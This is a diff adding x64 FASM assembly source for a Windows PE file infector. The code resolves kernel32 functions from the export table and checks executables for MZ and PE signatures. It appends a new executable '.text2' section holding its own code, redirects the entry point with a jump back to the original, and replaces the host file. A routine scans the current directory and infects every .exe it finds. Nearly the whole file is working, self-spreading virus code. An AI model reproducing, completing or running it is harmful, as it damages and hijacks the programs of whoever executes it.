@@ -1,0 +1,1061 @@
+format binary
+use64
+
+start:
+jmp main
+
+; just take from compiled code :D
+align_func:
+	push   rbp
+	mov    rbp,rsp
+	mov    dword [rbp+0x10],ecx
+	mov    dword [rbp+0x18],edx
+	mov    edx,dword [rbp+0x10]
+	mov    eax,dword [rbp+0x18]
+	add    eax,edx
+	sub    eax,0x1
+	mov    edx,0x0
+	div    dword [rbp+0x18]
+	imul   eax,dword [rbp+0x18]
+	pop    rbp
+	ret
+
+; just take from compiled code :D
+my_strlen:
+	push   rbp
+	mov    rbp,rsp
+	sub    rsp,0x10
+	mov    qword [rbp+0x10],rcx
+	mov    dword [rbp-0x4],0x0
+	jmp    .my_strlen_start
+.my_strlen_again:
+	add    dword [rbp-0x4],0x1
+.my_strlen_start:
+	mov    eax, dword [rbp-0x4]
+	movsxd rdx, eax
+	mov    rax, qword [rbp+0x10]
+	add    rax, rdx
+	movzx  eax, byte [rax]
+	test   al,al
+	jne    .my_strlen_again
+	mov    eax,dword [rbp-0x4]
+	add    rsp,0x10
+	pop    rbp
+	ret
+
+; just take from compiled code :D
+my_strcmp:
+	movzx  r8d, byte [rcx]
+	cmp    r8b, byte [rdx]
+	jne    .my_strcmp_end
+	xor    eax,eax
+	jmp    .my_strcmp_test
+	nop    dword [rax]
+.my_strcmp_next:
+	movzx  r8d, byte [rcx+rax*1+0x1]
+	add    rax, 0x1
+	cmp    r8b, byte [rdx+rax*1]
+	jne    .my_strcmp_end
+.my_strcmp_test:
+	test   r8b,r8b
+	jne    .my_strcmp_next
+	xor    eax,eax
+	ret
+	nop    dword [rax+rax*1+0x0]
+.my_strcmp_end:
+	mov    eax,0x1
+	ret
+
+; just take from compiled code :D
+my_memcpy:
+	push   rbp
+	mov    rbp,rsp
+	sub    rsp,0x10
+	mov    qword [rbp+0x10],rcx
+	mov    qword [rbp+0x18],rdx
+	mov    dword [rbp+0x20],r8d
+	mov    dword [rbp-0x4],0x0
+	jmp    .my_memcpy_start
+.my_memcpy_again:
+	mov    edx,dword [rbp-0x4]
+	mov    rax, qword [rbp+0x18]
+	add    rax,rdx
+	mov    ecx,dword [rbp-0x4]
+	mov    rdx, qword [rbp+0x10]
+	add    rdx,rcx
+	movzx  eax, byte [rax]
+	mov    byte [rdx],al
+	add    dword [rbp-0x4],0x1
+.my_memcpy_start:
+	mov    eax, dword [rbp-0x4]
+	cmp    eax, dword [rbp+0x20]
+	jne    .my_memcpy_again
+	nop
+	nop
+	add    rsp,0x10
+	pop    rbp
+	ret
+
+my_memset:
+	push   rbp
+	mov    rbp,rsp
+	sub    rsp,0x10
+	mov    qword [rbp+0x10],rcx
+	mov    eax,edx
+	mov    dword [rbp+0x20],r8d
+	mov    byte [rbp+0x18],al
+	mov    dword [rbp-0x4],0x0
+	jmp    .my_memset_start
+.my_memset_again:
+	mov    edx,dword [rbp-0x4]
+	mov    rax,qword [rbp+0x10]
+	add    rdx,rax
+	movzx  eax,byte [rbp+0x18]
+	mov    byte [rdx],al
+	add    dword [rbp-0x4],0x1
+.my_memset_start:
+	mov    eax,dword [rbp-0x4]
+	cmp    eax,dword [rbp+0x20]
+	jne    .my_memset_again
+	nop
+	nop
+	add    rsp,0x10
+	pop    rbp
+	ret
+
+; print a single char, char value is from rcx
+my_putchar:
+	push rbp
+	mov rbp, rsp
+	sub rsp, 0x30
+	mov byte [rsp + 0x29], cl
+	mov rcx, [stdout_handle]
+	lea rdx, [rsp + 0x29]
+	mov r8, 1
+	mov r9, 0
+	mov qword [rsp + 0x20], 0
+	mov rax, [write_file]
+	call rax
+	add rsp, 0x30
+	pop rbp
+	ret
+
+; prints string in rcx
+my_puts:
+	push rbp
+	mov rbp, rsp
+	sub rsp, 0x28
+	push rcx
+	call my_strlen ; rax = len of rcx
+	mov rcx, [stdout_handle]
+	pop rdx
+	mov r8, rax
+	mov r9, 0
+	mov rax, [write_file]
+	mov qword [rsp + 0x20], 0
+	call rax
+	add rsp, 0x28
+	pop rbp
+	ret
+
+; prints string in rcx, with addtional \n
+; if rcx == 0, don't print
+my_println:
+	push rbp
+	mov rbp, rsp
+	sub rsp, 0x30
+	test rcx, rcx
+	jz .my_println_no_puts_rcx
+	call my_puts
+.my_println_no_puts_rcx:
+	mov cl, 0x0a
+	call my_putchar
+	add rsp, 0x30
+	pop rbp
+	ret
+
+find_func:
+	push rbp
+	mov rbp, rsp
+	push rbx
+	push r12
+	mov r12, rcx
+
+	mov r13d, dword [number_of_name]
+
+	mov qword [i], 0
+.find_func_for_again:
+	cmp qword [i], r13
+	jge .find_func_for_over
+	; kernel[address_of_name[i]]
+	mov rbx, [i]
+	mov rax, [address_of_name]
+	lea rax, [rax + rbx * 4]
+	mov eax, dword [rax] ; eax = address_of_name[i]
+	mov rbx, [kernel32]
+	lea rbx, [rbx + rax]
+	mov rax, rbx
+
+	mov rcx, rax
+	mov rdx, r12
+	call my_strcmp
+	test rax, rax
+	jz .find_func_for_over
+	inc qword [i]
+	jmp .find_func_for_again
+.find_func_for_over:
+	mov rbx, [i]
+	mov rax, [address_of_function]
+	lea rax, [rax + rbx * 4]
+	mov eax, dword [rax]
+	mov rbx, [kernel32]
+	lea rbx, [rbx + rax]
+	mov rax, rbx
+	pop r12
+	pop rbx
+	pop rbp
+	ret
+
+infect:
+	h_file_in = 0x13c8
+	h_file_out = 0x13b0
+	name = 0x1420
+	new_name = 0x280
+	page = 0x380
+	last_virtual_address = 0x13f0
+	last_raw_data = 0x13ec
+	old_entry_point = 0x13ac
+	new_entry_point = 0x13a8
+	bytes_write = 0x1384
+	bytes_read = 0x1388
+	page_read = 0x13dc
+	total_read = 0x13d8
+	to_read = 0x13e0
+	push   rbp
+	push   rdi
+	push   rsi
+	sub    rsp,0x1480
+	lea    rbp,[rsp+0x80]
+	mov    qword [rbp+name],rcx
+	mov    rax,qword [rbp+name]
+	mov    qword [rsp+0x30],0x0
+	mov    dword [rsp+0x28],0x0
+	mov    dword [rsp+0x20],0x3
+	mov    r9d,0x0
+	mov    r8d,0x0
+	mov    edx,0x80000000
+	mov    rcx,rax
+	mov    rax,[create_file_a]
+	call   rax
+	mov    qword [rbp+h_file_in],rax
+	cmp    qword [rbp+h_file_in],0xffffffffffffffff
+	jne    .infect_ok_open_read_file
+	mov    eax,0x1
+	jmp    .infect_end_func
+.infect_ok_open_read_file:
+	; lea rcx, [ok_open_read_file_text]
+	; call my_println
+	mov    dword [rbp+0x13c4],0xa000
+	mov    rax,qword [rbp+name]
+	mov    rcx,rax
+	call   my_strlen
+	mov    dword [rbp+0x13c0],eax
+	mov    dword [rbp+0x13fc],0x0
+	jmp    .infect_for_start_set_new_name
+.infect_for_again_set_new_name:
+	mov    eax,dword [rbp+0x13fc]
+	movsxd rdx,eax
+	mov    rax,qword [rbp+name]
+	add    rax,rdx
+	movzx  edx,byte [rax]
+	mov    eax,dword [rbp+0x13fc]
+	cdqe
+	mov    byte [rbp+rax*1+new_name],dl
+	add    dword [rbp+0x13fc],0x1
+.infect_for_start_set_new_name:
+	mov    eax,dword [rbp+0x13c0]
+	sub    eax,0x4
+	cmp    dword [rbp+0x13fc],eax
+	jl     .infect_for_again_set_new_name
+	mov    eax,dword [rbp+0x13c0]
+	sub    eax,0x4
+	cdqe
+	mov    byte [rbp+rax*1+new_name],0x0
+	lea    rax,[dash_infect_exe_text]
+	mov    qword [rbp+0x13b8],rax
+	mov    dword [rbp+0x13f8],0x0
+	jmp    .infect_for_start_copy_infect_exe
+.infect_for_again_copy_infect_exe:
+	mov    eax,dword [rbp+0x13f8]
+	movsxd rdx,eax
+	mov    rax,qword [rbp+0x13b8]
+	add    rax,rdx
+	mov    edx,dword [rbp+0x13c0]
+	lea    ecx,[rdx-0x4]
+	mov    edx,dword [rbp+0x13f8]
+	add    ecx,edx
+	movzx  edx,byte [rax]
+	movsxd rax,ecx
+	mov    byte [rbp+rax*1+new_name],dl
+	add    dword [rbp+0x13f8],0x1
+.infect_for_start_copy_infect_exe:
+	cmp    dword [rbp+0x13f8],0xc
+	jle    .infect_for_again_copy_infect_exe
+	mov    eax,dword [rbp+0x13c0]
+	add    eax,0x9
+	cdqe
+	mov    byte [rbp+rax*1+new_name],0x0
+	; lea rcx, [rbp + new_name]
+	; call my_println
+
+	lea    rcx,[rbp+bytes_read]
+	lea    rdx,[rbp+0x240]
+	mov    rax,qword [rbp+h_file_in]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,rcx
+	mov    r8d,0x40
+	mov    rcx,rax
+	mov    rax,[read_file]
+	call   rax
+	movzx  eax,word [rbp+0x240]
+	cmp    ax,0x5a4d
+	je     .infect_ok_dos_signature
+	; lea rcx, [not_ok_dos_signature_text]
+	; call my_println
+	mov    rcx,qword [rbp+h_file_in]
+	mov    rax,[close_handle]
+	call   rax
+	mov    eax,0x1
+	jmp    .infect_end_func
+.infect_ok_dos_signature:
+	; lea rcx, [ok_dos_signature_text]
+	; call my_println
+	mov    eax,dword [rbp+0x27c]
+	cdqe
+	mov    rdx,rax
+	mov    rax,qword [rbp+h_file_in]
+	mov    r9d,0x0
+	mov    r8d,0x0
+	mov    rcx,rax
+	mov    rax,[set_file_pointer_ex]
+	call   rax
+	lea    rcx,[rbp+bytes_read]
+	lea    rdx,[rbp+0x130]
+	mov    rax,qword [rbp+h_file_in]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,rcx
+	mov    r8d,0x108
+	mov    rcx,rax
+	mov    rax,[read_file]
+	call   rax
+	mov    eax,dword [rbp+0x130]
+	cmp    eax,0x4550
+	je     .infect_ok_nt_signature
+	; lea rcx, [not_ok_nt_signature_text]
+	; call my_println
+	mov    rcx,qword [rbp+h_file_in]
+	mov    rax,[close_handle]
+	call   rax
+	mov    eax,0x1
+	jmp    .infect_end_func
+.infect_ok_nt_signature:
+	; lea rcx, [ok_nt_signature_text]
+	; call my_println
+	mov    dword [rbp+0x13f4],0x0
+	mov    dword [rbp+last_virtual_address],0x0
+	mov    dword [rbp+last_raw_data],0x0
+	mov    dword [rbp+0x13e8],0x0
+	jmp    .infect_for_for_section_start
+
+.infect_for_for_section_again:
+	lea    rcx,[rbp+bytes_read]
+	lea    rdx,[rbp+0x100]
+	mov    rax,qword [rbp+h_file_in]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,rcx
+	mov    r8d,0x28
+	mov    rcx,rax
+	mov    rax,[read_file]
+	call   rax
+	lea    rdx,[dot_text2_text]
+	lea    rax,[rbp+0x100]
+	mov    rcx,rax
+	call   my_strcmp
+	test   eax,eax
+	jne    .infect_for_for_section_is_not_text2
+	lea    rcx,[already_infected_text]
+	call   my_println
+	mov    rcx,qword [rbp+h_file_in]
+	mov    rax,[close_handle]
+	call   rax
+	mov    eax,0x1
+	jmp    .infect_end_func
+.infect_for_for_section_is_not_text2:
+	cmp    dword [rbp+0x13e8],0x0
+	jne    .infect_for_for_section_i_eq_0_start_of_first_section
+	mov    eax,dword [rbp+0x114]
+	mov    dword [rbp+0x13f4],eax
+.infect_for_for_section_i_eq_0_start_of_first_section:
+	mov    edx,dword [rbp+0x10c]
+	mov    eax,dword [rbp+0x108]
+	add    eax,edx
+	cmp    dword [rbp+last_virtual_address],eax
+	jae    .infect_for_for_section_last_virtual_address_not_update
+	mov    edx,dword [rbp+0x10c]
+	mov    eax,dword [rbp+0x108]
+	add    eax,edx
+	mov    dword [rbp+last_virtual_address],eax
+.infect_for_for_section_last_virtual_address_not_update:
+	mov    edx,dword [rbp+0x114]
+	mov    eax,dword [rbp+0x110]
+	add    eax,edx
+	cmp    dword [rbp+last_raw_data],eax
+	jae    .infect_for_for_section_repeat
+	mov    edx,dword [rbp+0x114]
+	mov    eax,dword [rbp+0x110]
+	add    eax,edx
+	mov    dword [rbp+last_raw_data],eax
+.infect_for_for_section_repeat:
+	add    dword [rbp+0x13e8],0x1
+.infect_for_for_section_start:
+	movzx  eax,word [rbp+0x136]
+	movzx  eax,ax
+	cmp    dword [rbp+0x13e8],eax
+	jl     .infect_for_for_section_again
+
+	lea    rax,[rbp+new_name]
+	mov    qword [rsp+0x30],0x0
+	mov    dword [rsp+0x28],0x0
+	mov    dword [rsp+0x20],0x2
+	mov    r9d,0x0
+	mov    r8d,0x0
+	mov    edx,0x40000000
+	mov    rcx,rax
+	mov    rax,[create_file_a]
+	call   rax
+
+	mov    qword [rbp+h_file_out],rax
+	mov    edx,0x0
+	mov    rax,qword [rbp+h_file_in]
+	mov    r9d,0x0
+	mov    r8d,0x0
+	mov    rcx,rax
+	mov    rax,[set_file_pointer_ex]
+	call   rax
+
+	lea    r8,[rbp+bytes_read]
+	mov    ecx,dword [rbp+0x13f4]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_in]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,r8
+	mov    r8d,ecx
+	mov    rcx,rax
+	mov    rax,[read_file]
+	call   rax
+
+	mov    eax,dword [rbp+0x158]
+	mov    dword [rbp+old_entry_point],eax
+	mov    edx,dword [rbp+0x168]
+	mov    eax,dword [rbp+last_virtual_address]
+	mov    ecx,eax
+	call   align_func
+	mov    dword [rbp+new_entry_point],eax
+
+	lea    rax,[rbp-0x10]
+	lea    rdx,[rbp+0x130]
+	mov    ecx,0x21
+	mov    rdi,rax
+	mov    rsi,rdx
+	rep movs qword [rdi],qword [rsi]
+	movzx  eax,word [rbp-0xa]
+	add    eax,0x1
+	mov    word [rbp-0xa],ax
+	mov    edx,dword [rbp+0xc]
+	mov    eax,dword [rbp+0x13c4]
+	add    eax,edx
+	mov    dword [rbp+0xc],eax
+	mov    edx,dword [rbp+0x40]
+	mov    eax,dword [rbp+0x13c4]
+	add    eax,edx
+	mov    dword [rbp+0x40],eax
+	mov    edx,dword [rbp+0x168]
+	mov    eax,dword [rbp+last_virtual_address]
+	mov    ecx,eax
+	call   align_func
+	mov    dword [rbp+0x18],eax
+	mov    eax,dword [rbp+0x27c]
+	cdqe
+	lea    rdx,[rbp+page]
+	lea    rcx,[rdx+rax*1]
+	lea    rax,[rbp-0x10]
+	mov    r8d,0x108
+	mov    rdx,rax
+	call   my_memcpy
+
+	mov    eax,dword [rbp+0x27c]
+	mov    ecx,eax
+	movzx  eax,word [rbp+0x136]
+	movzx  edx,ax
+	mov    eax,edx
+	shl    eax,0x2
+	add    eax,edx
+	shl    eax,0x3
+	add    eax,ecx
+	add    eax,0x108
+	mov    dword [rbp+0x13a4],eax
+	mov    rax,0x32747865742e
+	mov    qword [rbp-0x40],rax
+	mov    eax,dword [rbp+0x13c4]
+	mov    dword [rbp-0x38],eax
+	mov    edx,dword [rbp+0x168]
+	mov    eax,dword [rbp+last_virtual_address]
+	mov    ecx,eax
+	call   align_func
+	mov    dword [rbp-0x34],eax
+	mov    eax,dword [rbp+0x13c4]
+	mov    dword [rbp-0x30],eax
+	mov    edx,dword [rbp+0x16c]
+	mov    eax,dword [rbp+last_raw_data]
+	mov    ecx,eax
+	call   align_func
+	mov    dword [rbp-0x2c],eax
+	mov    dword [rbp-0x28],0x0
+	mov    dword [rbp-0x24],0x0
+	mov    word [rbp-0x20],0x0
+	mov    word [rbp-0x1e],0x0
+	mov    dword [rbp-0x1c],0xe0000020
+	mov    eax,dword [rbp+0x13a4]
+	lea    rdx,[rbp+page]
+	lea    rcx,[rdx+rax*1]
+	lea    rax,[rbp-0x40]
+	mov    r8d,0x28
+	mov    rdx,rax
+	call   my_memcpy
+
+	lea    r8,[rbp+bytes_write]
+	mov    ecx,dword [rbp+0x13f4]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_out]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,r8
+	mov    r8d,ecx
+	mov    rcx,rax
+	mov    rax,[write_file]
+	call   rax
+
+	mov    eax,dword [rbp+0x13f4]
+	mov    dword [rbp+0x13e4],eax
+	jmp    .infect_for_copy_until_last_raw_data_start
+.infect_for_copy_until_last_raw_data_again:
+	mov    eax,dword [rbp+last_raw_data]
+	sub    eax,dword [rbp+0x13e4]
+	mov    dword [rbp+to_read],eax
+	cmp    dword [rbp+to_read],0x1000
+	jbe    .infect_for_copy_until_last_raw_data_again_to_read_below_eq_page_size
+	mov    dword [rbp+to_read],0x1000
+.infect_for_copy_until_last_raw_data_again_to_read_below_eq_page_size:
+	lea    r8,[rbp+bytes_read]
+	mov    ecx,dword [rbp+to_read]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_in]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,r8
+	mov    r8d,ecx
+	mov    rcx,rax
+	mov    rax,[read_file]
+	call   rax
+	mov    dword [rbp+0x138c],eax
+	mov    eax,dword [rbp+to_read]
+	add    dword [rbp+0x13e4],eax
+	mov    ecx,dword [rbp+bytes_read]
+	lea    r8,[rbp+bytes_write]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_out]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,r8
+	mov    r8d,ecx
+	mov    rcx,rax
+	mov    rax,[write_file]
+	call   rax
+.infect_for_copy_until_last_raw_data_start:
+	mov    eax,dword [rbp+0x13e4]
+	cmp    eax,dword [rbp+last_raw_data]
+	jb     .infect_for_copy_until_last_raw_data_again
+
+	mov dword [rbp+bytes_read], 0
+	mov dword [rbp+total_read], 0
+	jmp .infect_while_copy_payload_start
+.infect_while_copy_payload_again:
+	mov    eax, dword [code_size_final]
+	sub    eax, dword [rbp+total_read]
+	mov    dword [rbp+to_read],eax
+	cmp    dword [rbp+to_read],0x1000
+	jbe    .infect_while_copy_payload_again_to_read_below_eq_page_size
+	mov    dword [rbp+to_read],0x1000
+.infect_while_copy_payload_again_to_read_below_eq_page_size:
+	mov    eax, dword [rbp+total_read]
+	lea    rcx, [rbp+page]
+	lea    rdx, [start]
+	add    rdx, rax
+	mov    r8d, dword [rbp+to_read]
+	mov    dword [rbp+bytes_read], r8d
+	call   my_memcpy
+
+	add    dword [rbp+page_read],0x1
+	mov    eax,dword [rbp+total_read]
+	mov    edx,dword [rbp+bytes_read]
+	add    eax,edx
+	mov    dword [rbp+total_read],eax
+	mov    eax,dword [rbp+bytes_read]
+	cmp    eax,0xfff
+	ja     .infect_while_copy_payload_not_yet
+	mov    eax,dword [rbp+bytes_read]
+	mov    edx,0x1000
+	sub    edx,eax
+	mov    eax,dword [rbp+bytes_read]
+	mov    ecx,eax
+	lea    rax,[rbp+page]
+	add    rax,rcx
+	mov    r8d,edx
+	mov    edx,0x90
+	mov    rcx,rax
+	call   my_memset
+	jmp    .infect_while_copy_payload_end_while
+.infect_while_copy_payload_not_yet:
+	lea    rcx,[rbp+bytes_write]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_out]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,rcx
+	mov    r8d,0x1000
+	mov    rcx,rax
+	mov    rax,[write_file]
+	call   rax
+.infect_while_copy_payload_start:
+	mov    eax, dword [rbp+total_read]
+	mov    edx, dword [code_size_final]
+	cmp    eax, edx
+	jb    .infect_while_copy_payload_again
+
+	; 0x0000000140001c49 <+1645>:  lea    rax,[rip+0x93ed]        # 0x14000b03d
+	; 0x0000000140001c50 <+1652>:  mov    qword [rsp+0x30],0x0
+	; 0x0000000140001c59 <+1661>:  mov    dword [rsp+0x28],0x0
+	; 0x0000000140001c61 <+1669>:  mov    dword [rsp+0x20],0x3
+	; 0x0000000140001c69 <+1677>:  mov    r9d,0x0
+	; 0x0000000140001c6f <+1683>:  mov    r8d,0x0
+	; 0x0000000140001c75 <+1689>:  mov    edx,0x80000000
+	; 0x0000000140001c7a <+1694>:  mov    rcx,rax
+	; 0x0000000140001c7d <+1697>:  mov    rax,qword [rip+0xd594]        # 0x14000f218 <__imp_CreateFileA>
+	; 0x0000000140001c84 <+1704>:  call   rax
+	; 0x0000000140001c86 <+1706>:  mov    qword [rbp+0x1398],rax
+	; 0x0000000140001c8d <+1713>:  mov    dword [rbp+page_read],0x0
+	; 0x0000000140001c97 <+1723>:  mov    dword [rbp+total_read],0x0
+	; 0x0000000140001ca1 <+1733>:  jmp    0x140001d82 <infect+1958>
+	; 0x0000000140001ca6 <+1738>:  lea    rcx,[rbp+bytes_read]
+	; 0x0000000140001cad <+1745>:  lea    rdx,[rbp+page]
+	; 0x0000000140001cb4 <+1752>:  mov    rax,qword [rbp+0x1398]
+	; 0x0000000140001cbb <+1759>:  mov    qword [rsp+0x20],0x0
+	; 0x0000000140001cc4 <+1768>:  mov    r9,rcx
+	; 0x0000000140001cc7 <+1771>:  mov    r8d,0x1000
+	; 0x0000000140001ccd <+1777>:  mov    rcx,rax
+	; 0x0000000140001cd0 <+1780>:  mov    rax,qword [rip+0xd599]        # 0x14000f270 <__imp_ReadFile>
+	; 0x0000000140001cd7 <+1787>:  call   rax
+	; 0x0000000140001cd9 <+1789>:  mov    dword [rbp+0x1394],eax
+	; 0x0000000140001cdf <+1795>:  cmp    dword [rbp+0x1394],0x0
+	; 0x0000000140001ce6 <+1802>:  je     0x140001cf6 <infect+1818>
+	; 0x0000000140001ce8 <+1804>:  mov    eax,dword [rbp+bytes_read]
+	; 0x0000000140001cee <+1810>:  test   eax,eax
+	; 0x0000000140001cf0 <+1812>:  je     0x140001d91 <infect+1973>
+	; 0x0000000140001cf6 <+1818>:  add    dword [rbp+page_read],0x1
+	; 0x0000000140001cfd <+1825>:  mov    edx,dword [rbp+total_read]
+	; 0x0000000140001d03 <+1831>:  mov    eax,dword [rbp+bytes_read]
+	; 0x0000000140001d09 <+1837>:  add    eax,edx
+	; 0x0000000140001d0b <+1839>:  mov    dword [rbp+total_read],eax
+	; 0x0000000140001d11 <+1845>:  mov    eax,dword [rbp+bytes_read]
+	; 0x0000000140001d17 <+1851>:  cmp    eax,0xfff
+	; 0x0000000140001d1c <+1856>:  ja     0x140001d4f <infect+1907>
+	; 0x0000000140001d1e <+1858>:  mov    eax,dword [rbp+bytes_read]
+	; 0x0000000140001d24 <+1864>:  mov    edx,0x1000
+	; 0x0000000140001d29 <+1869>:  sub    edx,eax
+	; 0x0000000140001d2b <+1871>:  mov    eax,dword [rbp+bytes_read]
+	; 0x0000000140001d31 <+1877>:  mov    ecx,eax
+	; 0x0000000140001d33 <+1879>:  lea    rax,[rbp+page]
+	; 0x0000000140001d3a <+1886>:  add    rax,rcx
+	; 0x0000000140001d3d <+1889>:  mov    r8d,edx
+	; 0x0000000140001d40 <+1892>:  mov    edx,0x90
+	; 0x0000000140001d45 <+1897>:  mov    rcx,rax
+	; 0x0000000140001d48 <+1900>:  call   0x14000159a <my_memset>
+	; 0x0000000140001d4d <+1905>:  jmp    0x140001d92 <infect+1974>
+	; 0x0000000140001d4f <+1907>:  lea    rcx,[rbp+bytes_write]
+	; 0x0000000140001d56 <+1914>:  lea    rdx,[rbp+page]
+	; 0x0000000140001d5d <+1921>:  mov    rax,qword [rbp+h_file_out]
+	; 0x0000000140001d64 <+1928>:  mov    qword [rsp+0x20],0x0
+	; 0x0000000140001d6d <+1937>:  mov    r9,rcx
+	; 0x0000000140001d70 <+1940>:  mov    r8d,0x1000
+	; 0x0000000140001d76 <+1946>:  mov    rcx,rax
+	; 0x0000000140001d79 <+1949>:  mov    rax,qword [rip+0xd538]        # 0x14000f2b8 <__imp_WriteFile>
+	; 0x0000000140001d80 <+1956>:  call   rax
+	; 0x0000000140001d82 <+1958>:  cmp    dword [rbp+page_read],0x9
+	; 0x0000000140001d89 <+1965>:  jle    0x140001ca6 <infect+1738>
+	; 0x0000000140001d8f <+1971>:  jmp    0x140001d92 <infect+1974>
+	; 0x0000000140001d91 <+1973>:  nop
+.infect_while_copy_payload_end_while:
+	mov    eax,dword [rbp+bytes_read]
+	add    eax,0x5
+	cmp    eax,0x1000
+	ja     .infect_if_have_space_current_page_else
+	mov    eax,dword [rbp+bytes_read]
+	mov    eax,eax
+	mov    byte [rbp+rax*1+page],0xe9
+	mov    edx,dword [rbp+total_read]
+	mov    eax,dword [rbp+new_entry_point]
+	add    eax,edx
+	mov    edx,dword [rbp+old_entry_point]
+	sub    edx,eax
+	mov    eax,dword [rbp+bytes_read]
+	mov    eax,eax
+	lea    rcx,[rax+0x1]
+	lea    rax,[rbp+page]
+	add    rax,rcx
+	sub    edx,0x5
+	mov    dword [rax],edx
+	lea    rcx,[rbp+bytes_write]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_out]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,rcx
+	mov    r8d,0x1000
+	mov    rcx,rax
+	mov    rax,[write_file]
+	call   rax
+	jmp    .infect_if_have_space_current_page_end_if
+.infect_if_have_space_current_page_else:
+	lea    rcx,[rbp+bytes_write]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_out]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,rcx
+	mov    r8d,0x1000
+	mov    rcx,rax
+	mov    rax,[write_file]
+	call   rax
+	add    dword [rbp+page_read],0x1
+	mov    edx,dword [rbp+total_read]
+	mov    eax,edx
+	sar    eax,0x1f
+	shr    eax,0x14
+	add    edx,eax
+	and    edx,0xfff
+	sub    edx,eax
+	mov    eax,edx
+	add    dword [rbp+total_read],eax
+	lea    rax,[rbp+page]
+	mov    r8d,0x1000
+	mov    edx,0x90
+	mov    rcx,rax
+	call   my_memset
+	mov    byte [rbp+page],0xe9
+	mov    edx,dword [rbp+total_read]
+	mov    eax,dword [rbp+new_entry_point]
+	add    eax,edx
+	mov    edx,dword [rbp+old_entry_point]
+	sub    edx,eax
+	lea    rax,[rbp+page]
+	add    rax,0x1
+	sub    edx,0x5
+	mov    dword [rax],edx
+	lea    rcx,[rbp+bytes_write]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_out]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,rcx
+	mov    r8d,0x1000
+	mov    rcx,rax
+	mov    rax,[write_file]
+	call   rax
+.infect_if_have_space_current_page_end_if:
+	lea    rax,[rbp+page]
+	mov    r8d,0x1000
+	mov    edx,0x90
+	mov    rcx,rax
+	call   my_memset
+	mov    eax,dword [rbp+page_read]
+	mov    dword [rbp+0x13d4],eax
+	jmp    .infect_for_spam_nop_start
+.infect_for_spam_nop_again:
+	lea    rcx,[rbp+bytes_write]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_out]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,rcx
+	mov    r8d,0x1000
+	mov    rcx,rax
+	mov    rax,[write_file]
+	call   rax
+	add    dword [rbp+0x13d4],0x1
+.infect_for_spam_nop_start:
+	cmp    dword [rbp+0x13d4],0x9
+	jle    .infect_for_spam_nop_again
+
+.infect_while_true_copy_until_eof_start:
+	lea    rcx,[rbp+bytes_read]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_in]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,rcx
+	mov    r8d,0x1000
+	mov    rcx,rax
+	mov    rax,[read_file]
+	call   rax
+	mov    dword [rbp+0x1390],eax
+	cmp    dword [rbp+0x1390],0x0
+	je     .infect_while_true_copy_until_eof_test_end_while_failed
+	mov    eax,dword [rbp+bytes_read]
+	test   eax,eax
+	je     .infect_while_true_copy_until_eof_end_while
+.infect_while_true_copy_until_eof_test_end_while_failed:
+	mov    ecx,dword [rbp+bytes_read]
+	lea    r8,[rbp+bytes_write]
+	lea    rdx,[rbp+page]
+	mov    rax,qword [rbp+h_file_out]
+	mov    qword [rsp+0x20],0x0
+	mov    r9,r8
+	mov    r8d,ecx
+	mov    rcx,rax
+	mov    rax,[write_file]
+	call   rax
+	jmp    .infect_while_true_copy_until_eof_start
+.infect_while_true_copy_until_eof_end_while:
+	nop
+
+	mov    rax,qword [rbp+h_file_in]
+	mov    rcx,rax
+	mov    rax,[close_handle]
+	call   rax
+	mov    rax,qword [rbp+h_file_out]
+	mov    rcx,rax
+	mov    rax,[close_handle]
+	call   rax
+
+	lea    rdx,[rbp+new_name]
+	mov    rax,qword [rbp+name]
+	mov    qword [rsp+0x28],0x0
+	mov    qword [rsp+0x20],0x0
+	mov    r9d,0x2
+	mov    r8d,0x0
+	mov    rcx,rax
+	mov    rax,[replace_file_a]
+	call   rax
+	test   eax,eax
+	jne    .infect_end_func_ok
+	mov    eax,0x1
+	jmp    .infect_end_func
+.infect_end_func_ok:
+	mov    eax,0x0
+.infect_end_func:
+	add    rsp,0x1480
+	pop    rsi
+	pop    rdi
+	pop    rbp
+	ret
+
+; just take from compiled code :D
+infect_all_cwd:
+	push   rbp
+	sub    rsp,0x170
+	lea    rbp,[rsp+0x80]
+	lea    rax,[rbp-0x60]
+	lea    rcx,[star_str]
+	mov    rdx,rax
+	mov    rax,[find_first_file_a]
+	call   rax
+	mov    qword [rbp+0xe8],rax
+.infect_all_cwd_next_file:
+	lea    rax,[rbp-0x60]
+	add    rax,0x2c
+	mov    rcx,rax
+	call   my_strlen
+	mov    dword [rbp+0xe4],eax
+	cmp    dword [rbp+0xe4],0x4
+	jle    .infect_all_cwd_file_len_leq_4_and_not_dot_exe
+	mov    eax,dword [rbp+0xe4]
+	cdqe
+	lea    rdx,[rax-0x4]
+	lea    rax,[rbp-0x60]
+	add    rax,0x2c
+	add    rax,rdx
+	lea    rdx,[dot_exe]
+	mov    rcx,rax
+	call   my_strcmp
+	test   eax,eax
+	jne    .infect_all_cwd_file_len_leq_4_and_not_dot_exe
+	lea    rcx, [found_exe_text]
+	call   my_puts
+	mov    rcx, '['
+	call   my_putchar
+	lea    rcx, [rbp - 0x60 + 0x2c]
+	call   my_puts
+	mov    rcx, ']'
+	call   my_putchar
+	xor    rcx, rcx
+	call   my_println
+	lea    rax,[rbp-0x60]
+	add    rax,0x2c
+	mov    rcx,rax
+	call   infect
